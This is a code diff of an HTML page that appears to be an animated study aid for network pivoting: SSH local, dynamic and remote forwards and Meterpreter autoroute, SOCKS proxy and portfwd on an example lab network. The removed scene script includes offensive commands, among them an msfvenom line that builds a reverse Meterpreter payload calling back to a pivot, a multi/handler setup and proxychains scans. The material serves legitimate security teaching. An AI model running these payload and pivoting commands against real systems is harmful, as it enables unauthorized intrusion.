@@ -5,69 +5,24 @@
 <meta name="claude:search" content="A network-simulator style, step-through animation of SSH local, dynamic (SOCKS) and remote port forwards and Meterpreter autoroute, SOCKS proxy and portfwd. Drawn laptop, server and desktop devices sit on a grid workspace joined by cables with link lights; envelope packets travel between them while an event list and a live TCP connection table update. A pentesting study aid resembling a network simulation lab.">
 <link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Sans:wght@400;500;600;700&family=IBM+Plex+Mono:wght@400;600&display=swap" rel="stylesheet">
-<style>
-/* VOICE: a network lab tool, crisp and technical
-   IDEA: a network simulator in simulation mode, running your pivot lab
-   PICTURE: grid workspace, drawn devices, cables with link lights, envelope PDUs, event list
-   COLOUR and TYPE: cool grey workspace, blue tunnel, red pivot-side, slate local, violet data; Plex Sans + Plex Mono
-   LAYOUT: app-like toolbar, big workspace, sim controls, caption + tables below */
-:root{color-scheme:light dark;--bg:light-dark(#f4f6f9,#0d1015);--ink:light-dark(#121722,#e7eaf0);--mute:light-dark(#5b6474,#98a1b2);--line:light-dark(#d6dbe3,#262c37);--card:light-dark(#fff,#161b23);--panel:light-dark(#fff,#141920);--grid:light-dark(#e3e8ef,#181d25);--grid2:light-dark(#d3dae4,#1f2530);--acc:light-dark(#1769e0,#4c94ff);--red:light-dark(#d63a40,#ff6168);--slate:light-dark(#66758a,#8b98ad);--vio:light-dark(#7c4dcc,#a887f0);--led:#26b34a;--bar:light-dark(#1b2230,#0a0d12)}
-:root[data-theme=light]{color-scheme:light}:root[data-theme=dark]{color-scheme:dark}
-*{box-sizing:border-box;min-width:0}
-body{margin:0;background:var(--bg);color:var(--ink);font:16px/1.55 'IBM Plex Sans',system-ui,sans-serif;overflow-x:clip}
-.band{padding:clamp(20px,3vw,40px) max(4vw,14px)}.wrap{max-width:1240px;margin:0 auto}
-h1,h2,h3{font-weight:600;line-height:1.1;text-wrap:balance;margin:0}code{font-family:'IBM Plex Mono',monospace;font-size:.88em;overflow-wrap:anywhere}
-pre,.scroll{overflow-x:auto}
-button{font:inherit;color:inherit;background:var(--panel);border:1px solid var(--line);border-radius:8px;min-height:44px;padding:0 14px;cursor:pointer}button:focus-visible{outline:2px solid var(--acc);outline-offset:2px}button:disabled{opacity:.35;cursor:default}
-.k-tun{--k:var(--acc)}.k-new{--k:var(--red)}.k-loc{--k:var(--slate)}.k-data{--k:var(--vio)}
-@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
-</style></head><body>
+<link rel="stylesheet" href="styles.css">
+<script>try{const t=localStorage.getItem('pivot-sim-theme');if(t==='light'||t==='dark')document.documentElement.dataset.theme=t}catch(e){}</script>
+<script src="scenes/ssh-local.js" defer></script>
+<script src="scenes/ssh-dynamic.js" defer></script>
+<script src="scenes/ssh-remote.js" defer></script>
+<script src="scenes/msf-socks.js" defer></script>
+<script src="scenes/msf-portfwd.js" defer></script>
+<script src="scenes/msf-reverse.js" defer></script>
+<script src="engine.js" defer></script>
+</head><body>
 
-<style>
-.top{background:var(--bar);color:#eef2f8;padding:18px max(4vw,14px) 0}
-.top h1{font-size:clamp(26px,3.6vw,40px);margin-bottom:8px}.top p{margin:0 0 14px;max-width:72ch;color:#aeb8c8}
-.tabs{display:flex;gap:6px;padding-bottom:12px}.tabs button{flex:none;white-space:nowrap;background:#273043;border-color:#334058;color:#dfe6f2}
-.tabs button[aria-selected=true]{background:var(--acc);border-color:var(--acc);color:#fff}.tabs .grp{flex:none;align-self:center;font-size:13px;color:#8d99ad;padding:0 2px 0 10px}
-</style>
 <header class="top"><div class="wrap">
-<h1>Where each connection really starts</h1>
+<div class="toprow"><h1>Where each connection really starts</h1>
+<div class="theme" id="theme" role="group" aria-label="Colour theme"><button data-t="auto" aria-pressed="true">Auto</button><button data-t="light" aria-pressed="false">Light</button><button data-t="dark" aria-pressed="false">Dark</button></div></div>
 <p>Simulation mode for a pivoting lab. Each technique is two or three ordinary TCP connections, with a program in the middle copying bytes. Step through and watch who listens, who dials, and what the target sees.</p>
 <div class="tabs scroll" id="tabs" role="tablist"></div>
 </div></header>
 
-<style>
-#stitle{font-size:clamp(21px,2.4vw,28px);margin:2px 0 6px}#skey{margin:0 0 14px;max-width:85ch;color:var(--mute)}
-.win{border:1px solid var(--line);border-radius:12px;overflow:hidden;background:var(--card);box-shadow:0 10px 30px -18px rgba(10,20,40,.45)}
-.wbar{display:flex;align-items:center;gap:10px;padding:8px 14px;border-bottom:1px solid var(--line);font-size:13px;color:var(--mute)}
-.wbar b{color:var(--ink);font-weight:600}.mode{margin-left:auto;display:inline-flex;align-items:center;gap:6px;background:color-mix(in srgb,var(--acc) 14%,transparent);color:var(--acc);font-weight:600;padding:3px 10px;border-radius:99px}
-.mode i{width:8px;height:8px;border-radius:50%;background:var(--acc)}
-.figw{overflow-x:auto}#fig{display:block;width:100%;min-width:780px;height:auto}
-#fig .gm{stroke:var(--grid)}#fig .gM{stroke:var(--grid2)}#fig .wsb{fill:var(--bg)}
-#fig .zone{stroke-width:1.5;stroke-dasharray:7 6}#fig .z1{fill:color-mix(in srgb,var(--acc) 6%,transparent);stroke:color-mix(in srgb,var(--acc) 45%,transparent)}
-#fig .z2{fill:color-mix(in srgb,var(--red) 6%,transparent);stroke:color-mix(in srgb,var(--red) 45%,transparent)}
-#fig .zp rect{fill:var(--card);stroke:var(--line)}#fig .zp text{font:600 12px 'IBM Plex Sans',system-ui,sans-serif;fill:var(--mute)}
-#fig .dev>rect{filter:drop-shadow(0 6px 10px rgba(10,20,40,.16));fill:var(--card);stroke:var(--line);stroke-width:1.2}#fig .hd{fill:color-mix(in srgb,var(--ink) 4%,var(--card))}
-#fig .hn{font:600 15px 'IBM Plex Sans',system-ui,sans-serif;fill:var(--ink)}#fig .ip{font:11px 'IBM Plex Mono',ui-monospace,monospace;fill:var(--mute)}
-#fig .cable{stroke:light-dark(#2a2f38,#7d8796);stroke-width:2.5}#fig .led{fill:var(--led)}#fig .port{fill:light-dark(#3a4352,#596579);stroke:var(--card);stroke-width:1.5}
-#fig .tp{fill:none;stroke:var(--acc);stroke-width:18;stroke-opacity:.18;stroke-linecap:round}
-#fig .tf{fill:none;stroke:var(--acc);stroke-width:3;stroke-dasharray:9 9;animation:flow 1s linear infinite;stroke-linecap:round}
-@keyframes flow{to{stroke-dashoffset:-18}}#fig #tunl{font:600 11px 'IBM Plex Mono',ui-monospace,monospace;fill:var(--acc)}
-#fig #blk path{fill:none;stroke:var(--red);stroke-width:1.6;stroke-dasharray:6 6}#fig #blk text{font:600 12px 'IBM Plex Sans',system-ui,sans-serif;fill:var(--red)}
-#fig .chip rect{fill:color-mix(in srgb,var(--ink) 4%,var(--card));stroke:var(--line);stroke-width:1.2}
-#fig .chip.lis rect{stroke:var(--ink);stroke-opacity:.6;stroke-dasharray:5 3}#fig .chip.hl rect{stroke:var(--acc);stroke-width:2.2;stroke-dasharray:none;stroke-opacity:1}
-#fig .ct{font:11px 'IBM Plex Mono',ui-monospace,monospace;fill:var(--ink)}#fig .tag{font:600 9.5px 'IBM Plex Mono',ui-monospace,monospace;fill:var(--led)}#fig .pd{fill:var(--slate)}#fig .lis .pd{fill:var(--led)}
-#fig .tr{fill:none;stroke:var(--k);stroke-width:2.2;stroke-opacity:.45;stroke-linejoin:round}
-#fig .env{fill:var(--k);stroke:color-mix(in srgb,var(--k) 70%,#000);stroke-width:1}#fig .flap{fill:none;stroke:#fff;stroke-width:1.6;stroke-linejoin:round}
-#fig .pill{fill:light-dark(#1b2230,#e7eaf0);fill-opacity:.9}#fig .pk text{font:600 10.5px 'IBM Plex Mono',ui-monospace,monospace;fill:light-dark(#fff,#0d1015)}
-#fig .pulse{fill:none;stroke:var(--k);stroke-width:3;transform-box:fill-box;transform-origin:center;animation:pulse .8s ease-out forwards}
-@keyframes pulse{from{transform:scale(.3);opacity:1}to{transform:scale(2.2);opacity:0}}
-#fig .xx{stroke:var(--red);stroke-width:4;stroke-linecap:round;fill:none}#fig .xt{font:600 11.5px 'IBM Plex Sans',system-ui,sans-serif;fill:var(--red)}
-.sim{display:flex;flex-wrap:wrap;align-items:center;gap:8px;padding:10px 14px;border-top:1px solid var(--line)}
-.sim button{min-width:44px}.sim .pri{background:var(--acc);border-color:var(--acc);color:#fff;font-weight:600}
-.clock{font:13px 'IBM Plex Mono',ui-monospace,monospace;color:var(--mute);margin-left:auto;white-space:nowrap}
-.dots{display:flex;gap:4px;flex-wrap:wrap}.dots button{min-height:30px;min-width:30px;padding:0;font-size:12px}.dots button.on{background:var(--ink);color:var(--card);border-color:var(--ink)}
-.note{font-size:13px;color:var(--mute);margin:8px 2px 0}
-</style>
 <section class="band" style="padding-bottom:10px"><div class="wrap">
 <h2 id="stitle"></h2><p id="skey"></p>
 <div class="win">
@@ -89,62 +44,34 @@ button{font:inherit;color:inherit;background:var(--panel);border:1px solid var(-
 <rect class="zone z1" x="12" y="38" width="500" height="400" rx="14"/><rect class="zone z2" x="518" y="38" width="470" height="400" rx="14"/>
 <g class="zp"><rect x="24" y="48" width="150" height="24" rx="12"/><text x="99" y="64" text-anchor="middle">Reachable from you</text></g>
 <g class="zp"><rect x="686" y="48" width="290" height="24" rx="12"/><text x="831" y="64" text-anchor="middle">Internal 10.40.8.0/22 · no route from you</text></g>
-<g id="blk"><path d="M155,100 Q515,0 865,100"/><text x="515" y="26" text-anchor="middle">no route</text></g>
-<g>
-<g class="dev"><rect x="30" y="100" width="250" height="310" rx="12"/><path class="hd" d="M30 112a12 12 0 0 1 12-12h226a12 12 0 0 1 12 12v58H30z"/><use href="#i-lap" x="42" y="112" width="62" height="46"/><text class="hn" x="114" y="132">Kali</text><text class="ip" x="114" y="150">attack host</text><text class="ip" x="114" y="164">eth0 203.0.113.10</text></g>
-<g class="dev"><rect x="400" y="100" width="230" height="310" rx="12"/><path class="hd" d="M400 112a12 12 0 0 1 12-12h206a12 12 0 0 1 12 12v58H400z"/><use href="#i-srv" x="410" y="112" width="62" height="46"/><text class="hn" x="482" y="132">jump01</text><text class="ip" x="482" y="150">dual-homed</text><text class="ip" x="482" y="164">2 NICs</text></g>
-<g class="dev" id="hW"><rect x="750" y="100" width="230" height="310" rx="12"/><path class="hd" d="M750 112a12 12 0 0 1 12-12h206a12 12 0 0 1 12 12v58H750z"/><use href="#i-pc" x="760" y="112" width="62" height="46"/><text class="hn" x="832" y="132">ws01</text><text class="ip" x="832" y="150">Windows target</text><text class="ip" x="832" y="164">10.40.10.30</text></g>
-</g>
-<line class="cable" x1="280" y1="262" x2="400" y2="262"/><line class="cable" x1="630" y1="262" x2="750" y2="262"/>
-<g id="tun"><line class="tp" x1="284" y1="262" x2="396" y2="262" filter="url(#glow)"/><line class="tf" x1="284" y1="262" x2="396" y2="262"/><text id="tunl" x="340" y="238" text-anchor="middle"></text></g>
-<g class="led"><path d="M292 256l8 6-8 6z"/><path d="M388 256l-8 6 8 6z"/><path d="M642 256l8 6-8 6z"/><path d="M738 256l-8 6 8 6z"/></g>
-<g class="port"><rect x="273" y="255" width="14" height="14" rx="3"/><rect x="393" y="255" width="14" height="14" rx="3"/><rect x="623" y="255" width="14" height="14" rx="3"/><rect x="743" y="255" width="14" height="14" rx="3"/></g>
-<text class="ip" x="268" y="290" text-anchor="end">eth0</text><text class="ip" x="412" y="248">eth0 198.51.100.20</text><text class="ip" x="618" y="290" text-anchor="end">eth1 10.40.10.5</text><text class="ip" x="762" y="290">eth0</text>
-<g id="chips"></g><g id="pk"></g>
+<g id="blk"></g>
+<g id="hosts"></g><g id="wires"></g><g id="trails"></g><g id="links"></g><g id="chips"></g><g id="pk"></g>
 </svg></div>
-<div class="sim"><button id="prev" aria-label="Previous step">⏮</button><button id="auto" class="pri" aria-label="Play all steps">▶ Play</button><button id="next" aria-label="Next step">⏭</button><button id="rep">↻ Replay</button><div class="dots" id="dots"></div><span class="clock" id="clock">Sim time 0.000 s</span></div>
+<div class="sim"><button id="prev" aria-label="Previous step"><svg viewBox="0 0 16 16" aria-hidden="true"><path d="M3 2h2v12H3zM14 2v12L6 8z"/></svg></button><button id="auto" class="pri" aria-label="Play all steps"><svg class="i-play" viewBox="0 0 16 16" aria-hidden="true"><path d="M4 2l10 6-10 6z"/></svg><svg class="i-pause" viewBox="0 0 16 16" aria-hidden="true"><path d="M3 2h4v12H3zM9 2h4v12H9z"/></svg><span>Play</span></button><button id="next" aria-label="Next step"><svg viewBox="0 0 16 16" aria-hidden="true"><path d="M11 2h2v12h-2zM2 2v12l8-6z"/></svg></button><button id="rep"><svg viewBox="0 0 16 16" aria-hidden="true"><path d="M8 2a6 6 0 1 0 6 6h-2a4 4 0 1 1-1.2-2.8L8.5 7.5H14V2l-1.8 1.8A6 6 0 0 0 8 2z"/></svg>Replay</button><div class="dots" id="dots"></div><span class="clock" id="clock">Sim time 0.000 s</span></div>
 </div>
 <p class="note">Example lab only: addresses come from documentation and private ranges. For study and authorized testing. Arrow keys step too.</p>
 </div></section>
 
-<style>
-.cap{display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1fr);gap:clamp(18px,2.5vw,32px);align-items:start}
-@media(max-width:880px){.cap{grid-template-columns:minmax(0,1fr)}}
-.pane{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:16px 18px}.pane+.pane{margin-top:16px}
-.pane h3{font-size:15px;margin-bottom:10px;color:var(--mute);font-weight:600}
-#sh{font-size:21px;margin-bottom:8px;color:var(--ink)}#sx{margin:0 0 12px}
-.cmd[hidden]{display:none}.cmd{display:flex;background:var(--bar);border-radius:8px;color:#e6ebf3}.cmd pre{margin:0;padding:12px 14px;flex:1;font:13.5px/1.5 'IBM Plex Mono',monospace;white-space:pre-wrap;overflow-wrap:anywhere}
-.cmd button{background:none;border:0;border-left:1px solid #334058;border-radius:0 8px 8px 0;color:#cfd8e6;font-size:14px}
-table{border-collapse:collapse;width:100%;font-size:14px}th{text-align:left;font-weight:600;color:var(--mute);font-size:12.5px;border-bottom:1.5px solid var(--line);padding:6px 8px}
-td{border-bottom:1px solid var(--line);padding:7px 8px;vertical-align:top}td code{font-size:12.5px;white-space:nowrap}
-.sq{display:inline-block;width:12px;height:12px;border-radius:3px;background:var(--k);vertical-align:-1px;margin-right:6px}.num{text-align:right;font-family:'IBM Plex Mono',monospace;font-size:12.5px}
-.empty{color:var(--mute)}#ev tr{animation:in .35s ease-out}@keyframes in{from{background:color-mix(in srgb,var(--acc) 18%,transparent)}}
-.ty{font:600 11.5px 'IBM Plex Mono',ui-monospace,monospace;padding:2px 7px;border-radius:5px;background:color-mix(in srgb,var(--k) 16%,transparent);color:var(--k)}
-@media(max-width:600px){table{font-size:13px}.stack thead{display:none}.stack tr{display:grid;padding-block:10px}.stack td{display:flow-root;border:0;padding:3px 0;padding-inline-start:8em;text-align:start}.stack td::before{content:attr(data-l);float:inline-start;width:7.5em;margin-inline-start:-8em;white-space:normal;color:var(--mute)}.stack td:empty{display:none}td code{white-space:normal}}
-</style>
 <section class="band" style="padding-top:8px"><div class="wrap cap">
 <div><div class="pane"><h3 id="pos"></h3><h2 id="sh"></h2><p id="sx"></p><div class="cmd" id="cmd"><pre id="cmdt"></pre><button id="cp">Copy</button></div></div>
-<div class="pane"><h3>TCP connections that exist right now</h3><table class="stack"><thead><tr><th>#</th><th>Where</th><th>From</th><th>To</th><th>What it is</th></tr></thead><tbody id="led"></tbody></table></div></div>
-<div class="pane"><h3>Event list</h3><table class="stack"><thead><tr><th>Vis</th><th class="num">Time (s)</th><th>Last device</th><th>At device</th><th>Type</th></tr></thead><tbody id="ev"></tbody></table></div>
+<div class="pane"><h3>TCP connections that exist right now</h3><table class="stack" id="ledt"><thead><tr><th>#</th><th>Where</th><th>From</th><th>To</th><th>What it is</th></tr></thead><tbody id="led"></tbody></table></div></div>
+<div class="pane"><h3>Event list</h3><table class="stack" id="evt"><thead><tr><th>Vis</th><th class="num">Time (s)</th><th>Last device</th><th>At device</th><th>Type</th></tr></thead><tbody id="ev"></tbody></table></div>
 </div></section>
 
-<style>.cmp td:first-child{font-weight:600;white-space:nowrap}.rule{max-width:80ch;margin:16px 0 0}</style>
 <section class="band" style="background:var(--card);border-top:1px solid var(--line)"><div class="wrap">
-<h2 style="font-size:clamp(22px,2.8vw,30px);margin-bottom:14px">All six side by side</h2>
-<div class="scroll"><table class="stack cmp"><thead><tr><th>Technique</th><th>Who listens first</th><th>Carrier opened by</th><th>Final connection made by</th><th>Source the receiver sees</th></tr></thead><tbody>
-<tr><td>ssh -L</td><td>You, 127.0.0.1:15432</td><td>You → jump01 :22</td><td>sshd on jump01, fixed destination</td><td>jump01 (here its own loopback)</td></tr>
-<tr><td>ssh -D</td><td>You, SOCKS on :9050</td><td>You → jump01 :22</td><td>sshd on jump01, destination per SOCKS request</td><td>10.40.10.5</td></tr>
-<tr><td>ssh -R</td><td>jump01, 10.40.10.5:9443</td><td>You → jump01 :22</td><td>Your ssh client → 127.0.0.1:4443</td><td>Handler sees 127.0.0.1</td></tr>
-<tr><td>autoroute + socks_proxy</td><td>You, msfconsole :9050</td><td>jump01 → you :5555</td><td>Meterpreter on jump01</td><td>10.40.10.5</td></tr>
-<tr><td>portfwd add</td><td>You, msfconsole :13389</td><td>jump01 → you :5555</td><td>Meterpreter on jump01</td><td>10.40.10.5</td></tr>
-<tr><td>portfwd add -R</td><td>jump01, Meterpreter :9002</td><td>jump01 → you :5555</td><td>msfconsole → 203.0.113.10:4446</td><td>Handler sees 203.0.113.10</td></tr>
-</tbody></table></div>
+<h2 style="font-size:clamp(22px,2.8vw,30px);margin-bottom:14px">Every technique side by side</h2>
+<div class="scroll"><table class="stack cmp" id="cmpt"><thead><tr><th>Technique</th><th>Who listens first</th><th>Carrier opened by</th><th>Final connection made by</th><th>Source the receiver sees</th></tr></thead><tbody id="cmpb"></tbody></table></div>
 <p class="rule"><b>Rule of thumb.</b> Forward modes listen on your side and dial out on the pivot side; reverse modes do the opposite. Which end opened the carrier is a separate question: once a tunnel is up, channels open in either direction. Only TCP streams ride these tunnels; raw SYN, ICMP and UDP never do.</p>
 <h3 style="font-size:17px;margin:28px 0 8px">References</h3>
 <ul style="margin:0;padding-left:20px;font-size:15px">
-<li><a href="https://man.openbsd.org/ssh">ssh(1)</a> and <a href="https://man.openbsd.org/sshd_config">sshd_config(5)</a>: -L, -D, -R, GatewayPorts, AllowTcpForwarding</li>
+<li><a href="https://man.openbsd.org/ssh">ssh(1)</a> and <a href="https://man.openbsd.org/sshd_config">sshd_config(5)</a>: -L, -D, -R, AllowTcpForwarding, and GatewayPorts (<code>no</code> keeps remote forwards on the local host, <code>yes</code> binds the wildcard address, <code>clientspecified</code> lets the client choose)</li>
 <li><a href="https://www.rfc-editor.org/rfc/rfc4254#section-7">RFC 4254 §7</a>: tcpip-forward, forwarded-tcpip and direct-tcpip channels</li>
-<li><a href="https://www.rfc-editor.org/rfc/rfc1928">RFC 1928</a>: SOCKS protocol</li>
+<li><a href="https://www.openssh.org/txt/socks4.protocol">SOCKS 4</a> and <a href="https://www.openssh.org/txt/socks4a.protocol">SOCKS 4A</a>: CONNECT and BIND are the only commands; 4A lets the proxy resolve the name</li>
+<li><a href="https://www.rfc-editor.org/rfc/rfc1928">RFC 1928</a>: SOCKS 5 protocol</li>
+<li><a href="https://github.com/openssh/openssh-portable/blob/master/channels.c">OpenSSH channels.c</a>: <code>channel_decode_socks4</code> and <code>channel_decode_socks5</code> accept only CONNECT</li>
+<li><a href="https://www.rfc-editor.org/rfc/rfc9293#section-3.10.7.1">RFC 9293 §3.10.7.1</a>: a segment that reaches no connection is answered with a reset</li>
+<li><a href="https://www.rfc-editor.org/rfc/rfc1122#section-3.2.2.6">RFC 1122 §3.2.2.6</a>: every host's IP layer answers ICMP echo requests</li>
+<li><a href="https://www.postgresql.org/docs/current/runtime-config-connection.html">PostgreSQL: connection settings</a>: <code>listen_addresses</code> defaults to <code>localhost</code></li>
 <li><a href="https://github.com/rofl0r/proxychains-ng">proxychains-ng</a>: connect() hooking via LD_PRELOAD</li>
 <li><a href="https://docs.metasploit.com/">Metasploit documentation</a>: autoroute, socks_proxy, portfwd</li>
 <li><a href="https://www.rfc-editor.org/rfc/rfc5737">RFC 5737</a>: the documentation address ranges used in this example</li>
@@ -152,167 +79,5 @@ td{border-bottom:1px solid var(--line);padding:7px 8px;vertical-align:top}td cod
 <p style="font-size:14px;color:var(--mute);margin:14px 0 0">Only use these techniques on systems you own or are authorized to test.</p>
 </div></section>
 
-<script>
-{
-const SC=[
-{id:'ssh-local',g:'SSH',tab:'Local  -L',tl:'SSH :22',dimW:1,title:'Local forward: ssh -L 15432:localhost:5432',
-key:'One fixed destination, chosen when you start ssh. Your machine listens; the pivot makes the last connection, so “localhost” means the pivot.',
-chips:{a1:{h:'A',s:0,t:'psql client'},a2:{h:'A',s:1,t:'127.0.0.1:15432',l:1},p1:{h:'P',s:0,t:'sshd :22'},p2:{h:'P',s:1,t:'127.0.0.1:5432 pgsql',l:1}},
-steps:[
-{h:'PostgreSQL listens only on the pivot’s loopback',ca:['a1','p1','p2'],hl:['p2'],x:'PostgreSQL listens on 127.0.0.1:5432, its default (<code>listen_addresses = \'localhost\'</code>). A loopback-bound socket only accepts connections that start on the same machine, so a SYN arriving on eth0 gets a reset.',cmd:'ss -lntp | grep \':5432\'   # on the pivot',f:[{p:['a1','Ae','Pl'],t:'SYN → 198.51.100.20:5432',k:'new',x:1,xt:'RST'}]},
-{h:'ssh opens the carrier and a listener on your machine',tun:1,ca:['a2'],hl:['a2'],la:[['c','tun','203.0.113.10:52014','198.51.100.20:22','SSH carrier']],x:'The ssh client makes one ordinary TCP connection to port 22, then binds 127.0.0.1:15432 on <b>your</b> host. The pivot gets no new listener. The destination <code>localhost:5432</code> is only remembered by the client for now.',cmd:'ssh -L 15432:localhost:5432 operator@198.51.100.20',f:[{p:['a1','Ae','Pl','p1'],t:'TCP → :22, SSH handshake',k:'tun'}]},
-{h:'Your client connects to your own loopback',hl:['a2'],la:[['l','loc','127.0.0.1:41822','127.0.0.1:15432','psql → ssh client']],x:'The psql client knows nothing about the tunnel. It completes a normal handshake with the ssh process on 127.0.0.1:15432. That is connection #2, and it never leaves your machine.',cmd:'psql -h 127.0.0.1 -p 15432 -U postgres',f:[{p:['a1','a2'],t:'SYN → 127.0.0.1:15432',k:'loc'}]},
-{h:'ssh asks sshd for a channel to “localhost:5432”',hl:['p1'],x:'Inside the encrypted session, ssh sends a <code>direct-tcpip</code> channel-open message naming host <code>localhost</code>, port 5432. sshd on the pivot resolves that name, which is why “localhost” means the pivot and not you.',f:[{p:['a2','Ae','Pl','p1'],t:'channel open: localhost:5432',k:'tun'}]},
-{h:'sshd makes the last connection, on the pivot',hl:['p2'],la:[['f','new','127.0.0.1:38110','127.0.0.1:5432','sshd → PostgreSQL, on the pivot']],x:'sshd calls connect() to 127.0.0.1:5432 from the pivot itself. To PostgreSQL this is a local client, so the loopback bind no longer stops you. sshd then confirms the channel.',f:[{p:['p1','p2'],t:'SYN → 127.0.0.1:5432',k:'new'},{p:['p1','Pl','Ae','a2'],t:'channel confirmed',k:'tun'}]},
-{h:'Bytes are copied across three sockets',x:'Three separate TCP connections now exist. ssh reads bytes from #2 and writes them into the channel; sshd writes them into #3, and replies go back the same way. TCP headers never cross the tunnel, only payload. Each extra <code>-L</code> adds another fixed destination.',cmd:'ssh -L 15432:localhost:5432 -L 8443:localhost:443 operator@198.51.100.20',f:[{p:['a1','a2','Ae','Pl','p1','p2'],t:'query bytes',k:'data'},{p:['p2','p1','Pl','Ae','a2','a1'],t:'result bytes',k:'data'}]}]},
 
-{id:'ssh-dynamic',g:'SSH',tab:'Dynamic  -D',tl:'SSH :22',title:'Dynamic forward: ssh -D 9050 + proxychains',
-key:'Same carrier as -L, but no fixed destination. Every new connection tells the SOCKS listener where it wants to go, so one tunnel reaches the whole subnet.',
-chips:{a1:{h:'A',s:0,t:'proxychains nmap -sT'},a2:{h:'A',s:1,t:'127.0.0.1:9050 SOCKS',l:1},p1:{h:'P',s:0,t:'sshd :22'},w1:{h:'W',s:0,t:'0.0.0.0:3389 RDP',l:1}},
-steps:[
-{h:'No route to the internal subnet',blk:1,ca:['a1','p1','w1'],x:'Your kernel looks up 10.40.10.30 and finds only the VPN routes, so the SYN goes nowhere useful. <code>ifconfig</code> on the pivot shows a second NIC, eth1, in 10.40.8.0/22. That second interface is what makes it a pivot.',cmd:'ifconfig   # on the pivot: eth0 and eth1',f:[{p:['a1','At','xA'],t:'SYN → 10.40.10.30:3389',k:'new',x:1,xt:'no route'}]},
-{h:'ssh -D starts a SOCKS server on your host',tun:1,ca:['a2'],hl:['a2'],la:[['c','tun','203.0.113.10:52020','198.51.100.20:22','SSH carrier']],x:'The ssh client connects to port 22 as before, but now listens on 9050 and speaks SOCKS there. The client still holds no destination. Each connection supplies its own.',cmd:'ssh -D 9050 operator@198.51.100.20',f:[{p:['a2','Ae','Pl','p1'],t:'TCP → :22, SSH handshake',k:'tun'}]},
-{h:'proxychains hijacks nmap’s connect()',hl:['a1','a2'],la:[['l','loc','127.0.0.1:43110','127.0.0.1:9050','nmap (via proxychains) → ssh']],x:'proxychains is loaded into nmap with LD_PRELOAD and replaces libc’s connect(). nmap asks for 10.40.10.30:3389; proxychains instead connects to 127.0.0.1:9050 (the <code>socks4</code> line in proxychains4.conf) and sends a SOCKS CONNECT naming the real destination.',cmd:'sudo proxychains nmap -v -Pn -sT -p3389 10.40.10.30',f:[{p:['a1','a2'],t:'SOCKS4 CONNECT 10.40.10.30:3389',k:'loc'}]},
-{h:'ssh turns the SOCKS request into a channel',hl:['p1'],x:'ssh reads the destination out of the SOCKS request and sends a <code>direct-tcpip</code> channel-open for 10.40.10.30:3389 through the tunnel. The mechanism matches -L; only the source of the destination differs.',f:[{p:['a2','Ae','Pl','p1'],t:'channel open: 10.40.10.30:3389',k:'tun'}]},
-{h:'sshd dials the target from eth1',hl:['w1'],la:[['f','new','10.40.10.5:49822','10.40.10.30:3389','sshd → RDP']],x:'The pivot’s kernel sends the SYN out of eth1, because 10.40.8.0/22 is directly attached there. Success travels back up the chain: channel confirmed, SOCKS “granted”, connect() returns 0, and nmap marks the port open. A closed port fails at the pivot, the channel is refused, SOCKS rejects, and nmap marks it closed. That chain is the reason <code>-sT</code> works.',f:[{p:['p1','Pr','We','w1'],t:'SYN 10.40.10.5 → :3389',k:'new'},{p:['w1','We','Pr','p1'],t:'SYN-ACK',k:'new'},{p:['p1','Pl','Ae','a2','a1'],t:'SOCKS: granted',k:'tun'}]},
-{h:'The target sees the pivot, not you',x:'Data now flows across three connections. Windows logs a client of 10.40.10.5. xfreerdp and msfconsole work through proxychains the same way, because they also open TCP with connect().',cmd:'proxychains xfreerdp /v:10.40.10.30 /u:<user> /p:<pass>',f:[{p:['a1','a2','Ae','Pl','p1','Pr','We','w1'],t:'RDP bytes',k:'data'},{p:['w1','We','Pr','p1','Pl','Ae','a2','a1'],t:'RDP bytes',k:'data'}]},
-{h:'What can’t ride the tunnel',x:'<code>-sS</code> builds packets on a raw socket, and ping sends ICMP. Neither calls connect(), so proxychains never sees them; they hit your routing table and die. SOCKS4 only has TCP CONNECT, and SSH channels carry TCP streams only. Use <code>-Pn -sT</code>, and do host discovery on the pivot itself. Treat <code>-sn</code> through SOCKS as unreliable.',cmd:'sudo proxychains nmap --unprivileged -v -sn 10.40.10.1-200   # TCP 80/443 probes only',f:[{p:['a1','At','xA'],t:'raw SYN (-sS)',k:'new',x:1,xt:'bypasses proxychains'},{p:['a1','At','xA'],t:'ICMP echo',k:'new',x:1}]}]},
-
-{id:'ssh-remote',g:'SSH',tab:'Remote  -R',tl:'SSH :22',title:'Remote forward: ssh -R 10.40.10.5:9443:127.0.0.1:4443',
-key:'You still dial out to the pivot, but you ask it to listen. A connection that reaches the pivot is carried back to a port on your host.',
-chips:{a1:{h:'A',s:0,t:'0.0.0.0:4443 handler',l:1},a2:{h:'A',s:1,t:'ssh client'},p1:{h:'P',s:0,t:'sshd :22'},p2:{h:'P',s:1,t:'10.40.10.5:9443',l:1},w1:{h:'W',s:0,t:'winagent.exe'}},
-steps:[
-{h:'The callback can’t get home',blk:1,ca:['p1','w1'],hl:['w1'],x:'A reverse payload makes the target dial out. Windows has no route to 203.0.113.10, but it can reach the pivot’s internal address. So the payload’s LHOST is the pivot, and something on the pivot has to carry the connection back to you.',cmd:'msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.40.10.5 LPORT=9443 -f exe -o winagent.exe',f:[{p:['w1','Wt','xW'],t:'SYN → 203.0.113.10:4443',k:'new',x:1,xt:'no route'}]},
-{h:'The handler listens on your host',ca:['a1'],hl:['a1'],x:'The handler binds 0.0.0.0:4443 here. Note the two numbers: the payload dials 9443 on the pivot, and the handler waits on 4443 on your host. The -R forward is what joins them.',cmd:'use exploit/multi/handler\nset payload windows/x64/meterpreter/reverse_https\nset lhost 0.0.0.0\nset lport 4443\nrun'},
